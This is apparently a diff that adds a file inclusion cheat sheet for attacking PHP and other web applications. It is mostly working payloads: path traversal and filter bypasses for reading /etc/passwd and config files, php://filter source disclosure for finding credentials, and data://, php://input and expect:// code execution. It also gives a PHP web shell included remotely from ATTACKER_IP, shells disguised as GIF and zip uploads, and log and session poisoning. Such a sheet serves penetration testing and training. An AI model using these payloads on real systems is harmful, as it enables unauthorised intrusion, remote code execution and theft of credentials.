@@ -1,0 +1,235 @@
+==================================================================
+FILE INCLUSION -- CHEAT SHEET
+Focus: techniques, filters, wrappers, poisoning methods
+Not just payloads -- understanding WHY each one works
+==================================================================
+
+
+##################################################################
+# 1. THE CORE IDEA
+##################################################################
+
+# The vulnerable pattern:
+include($_GET['page']);           # PHP
+res.render(req.query.page);       # Node.js
+java.io.File(req.getParam("f"))  # Java
+
+# Every test starts here -- if you see a ?page= or ?lang= parameter,
+# try breaking it with a single quote or traversal path first.
+
+http://target/index.php?lang=../../../../etc/passwd
+# Basic path traversal -- go up enough directories to escape the webroot
+
+
+##################################################################
+# 2. BASIC BYPASSES -- WHEN SIMPLE TRAVERSAL DOESN'T WORK
+##################################################################
+
+# App strips ../ but only ONCE (non-recursive):
+?lang=....//....//....//etc/passwd
+# "Removing ../ from ....// leaves ../ behind" -- the filter defeats itself
+
+# App checks for ../ literally -- URL-encode the slashes:
+?lang=..%2F..%2F..%2Fetc%2Fpasswd
+?lang=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd  # Double-encoded
+
+# App enforces that path must START with a certain folder:
+?lang=/var/www/html/../../../../etc/passwd
+# Satisfy the check, then traverse out anyway
+
+# App appends .php -- null byte truncates it (PHP < 5.5 only):
+?lang=../../../../etc/passwd%00
+
+# App appends extension -- path truncation (older PHP only):
+?lang=../../../../etc/passwd/./././[repeat 2048+ times]
+# PHP truncates the string internally before the .php gets appended
+
+
+##################################################################
+# 3. PHP FILTER -- READ SOURCE CODE WITHOUT EXECUTING IT
+##################################################################
+
+# PRINCIPLE: php://filter transforms file content BEFORE PHP touches it.
+# Base64-encoding the file means PHP gets back text, not code -- no execution.
+
+?lang=php://filter/read=convert.base64-encode/resource=config
+# Returns base64 of config.php source -- decode locally to find credentials
+
+?lang=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini
+# Read php.ini to check allow_url_include, disable_functions, open_basedir
+
+echo 'BASE64STRING' | base64 -d
+# Always decode on your own machine
+
+# Other useful filters:
+?lang=php://filter/read=string.rot13/resource=config        # ROT13
+?lang=php://filter/read=string.toupper/resource=config      # Uppercase (confirms exec)
+
+# Chain multiple conversions:
+?lang=php://filter/read=convert.base64-encode|convert.base64-encode/resource=config
+
+
+##################################################################
+# 4. PHP WRAPPERS -- DIRECT CODE EXECUTION
+##################################################################
+
+# PRINCIPLE: some wrappers don't just read -- they let you inject and run code.
+# All of these require allow_url_include=On in php.ini (verify via filter first).
+
+# -- data:// --
+# Inject a PHP payload directly in the URL parameter (no file needed).
+echo '<?php system($_GET[0]); ?>' | base64
+# -> PD9waHAgc3lzdGVtKCRfR0VUWzBdKTsgPz4=
+
+?lang=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWzBdKTsgPz4=&0=id
+# The server decodes, runs the PHP, cmd comes back in the response
+
+# Without base64 (only works if < > are not filtered):
+?lang=data://text/plain,<?php system($_GET[0]); ?>&0=id
+
+# -- php://input --
+# Payload goes in the POST body instead of the URL -- cleaner for special chars.
+curl -s -X POST --data '<?php system($_GET[0]); ?>' 'http://target/index.php?lang=php://input&0=id'
+
+# -- expect:// --
+# Executes a command directly -- even simpler, but requires the expect extension.
+?lang=expect://id
+?lang=expect://whoami
+
+# How to check if expect is available:
+?lang=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini
+# Decode the output and grep for 'expect' -- if extension=expect.so exists, it's on.
+
+
+##################################################################
+# 5. REMOTE FILE INCLUSION (RFI)
+##################################################################
+
+# PRINCIPLE: same as LFI but the path is a URL -- the SERVER fetches your file.
+# Requires allow_url_include=On (and usually allow_url_fopen=On too).
+
+# Step 1: host a PHP shell
+echo '<?php system($_GET["cmd"]); ?>' > shell.php
+python3 -m http.server 80           # HTTP
+python3 -m pyftpdlib -p 21          # FTP (if HTTP is blocked)
+
+# Step 2: include it
+?lang=http://ATTACKER_IP/shell.php&cmd=id
+?lang=ftp://ATTACKER_IP/shell.php&cmd=id
+
+# SMB alternative (Windows targets):
+?lang=\\ATTACKER_IP\share\shell.php
+
+# Verify allow_url_include before trying:
+?lang=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini
+# Decode and look for: allow_url_include = On
+
+
+##################################################################
+# 6. LFI + FILE UPLOADS -- INJECT THROUGH AN EXISTING FEATURE
+##################################################################
+
+# PRINCIPLE: upload a file containing PHP code disguised as an image,
+# then use LFI to include it. The PHP engine executes anything that looks like PHP.
+
+# Magic bytes trick -- prepend GIF header so the image check passes:
+echo 'GIF8<?php system($_GET["cmd"]); ?>' > shell.gif
+# Upload via the app's normal upload feature, then:
+?lang=./uploads/shell.gif&cmd=id
+
+# SVG also works (XML-based, can embed PHP):
+# <svg><?php system($_GET["cmd"]); ?></svg>  -> save as shell.svg
+
+# Zip wrapper -- if the app accepts zip uploads:
+echo '<?php system($_GET["cmd"]); ?>' > shell.php
+zip shell.jpg shell.php             # Package as zip with image name
+?lang=zip://./uploads/shell.jpg%23shell.php&cmd=id
+# %23 = # -- references shell.php inside the zip archive
+
+# Phar wrapper (similar to zip):
+# Craft a .phar archive, rename it .gif, upload, include with phar://
+
+
+##################################################################
+# 7. LOG POISONING -- INJECT INTO A FILE THE SERVER WRITES
+##################################################################
+
+# PRINCIPLE: if you can control something that gets written to a log,
+# AND you can include that log via LFI, you have RCE.
+
+# -- Apache / Nginx access log --
+# User-Agent is logged verbatim on every request:
+curl -s 'http://target/index.php' -H 'User-Agent: <?php system($_GET["cmd"]); ?>'
+# Now include the log:
+?lang=/var/log/apache2/access.log&cmd=id
+?lang=/var/log/nginx/access.log&cmd=id
+
+# -- SSH auth log --
+# Failed SSH username attempts are logged:
+ssh '<?php system($_GET["cmd"]); ?>'@target   # (the "username" is the payload)
+?lang=/var/log/auth.log&cmd=id
+
+# -- PHP session file --
+# If a session value is reflected from user input:
+?lang=<?php system($_GET["cmd"]); ?>           # Set this as a parameter that goes into the session
+?lang=/var/lib/php/sessions/sess_YOURSESSIONID&cmd=id
+
+# Find your session ID in the PHPSESSID cookie:
+curl -v http://target/ 2>&1 | grep -i set-cookie
+
+# -- Common log paths to try --
+/var/log/apache2/access.log
+/var/log/apache2/error.log
+/var/log/nginx/access.log
+/var/log/nginx/error.log
+/var/log/auth.log
+/var/log/sshd.log
+/var/log/mail
+/proc/self/fd/1          # stdout of the current process
+/proc/self/environ       # environment variables
+
+
+##################################################################
+# 8. AUTOMATED SCANNING
+##################################################################
+
+ffuf -w /opt/useful/seclists/Discovery/Web-Content/burp-parameter-names.txt:FUZZ \
+  -u 'http://target/index.php?FUZZ=value' -fs SIZE
+# Find the vulnerable parameter name first
+
+ffuf -w /opt/useful/seclists/Fuzzing/LFI/LFI-Jhaddix.txt:FUZZ \
+  -u 'http://target/index.php?lang=FUZZ' -fs SIZE
+# Fuzz with LFI payload list -- LFI-Jhaddix.txt tries hundreds of traversal patterns
+
+
+##################################################################
+# DECISION GUIDE -- "What should I try next?"
+##################################################################
+
+Simple ../ traversal fails
+  -> Try bypass techniques (double-encode, non-recursive bypass, approved-path prefix)
+
+Can read files but no code execution
+  -> Try php://filter to read source code (config files, find credentials)
+  -> Check php.ini for allow_url_include=On (enables wrappers/RFI)
+  -> Look for a file you can POISON (logs, session files, uploads)
+
+allow_url_include=On confirmed
+  -> data:// or php://input for direct RCE (no need for file uploads)
+  -> RFI if you want a full shell hosted externally
+
+Can upload files
+  -> Embed PHP in image (GIF magic bytes) + include via LFI
+  -> Try zip:// or phar:// wrappers for the uploaded archive
+
+Can include logs
+  -> Poison User-Agent -> include the log -> RCE
+
+Nothing works, WAF is blocking common patterns
+  -> Try encoding variations (%2e%2e%2f, double encode, unicode)
+  -> Try longer traversal paths (../../../../../../../../../../etc/passwd)
+  -> Automate with LFI-Jhaddix.txt via ffuf
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
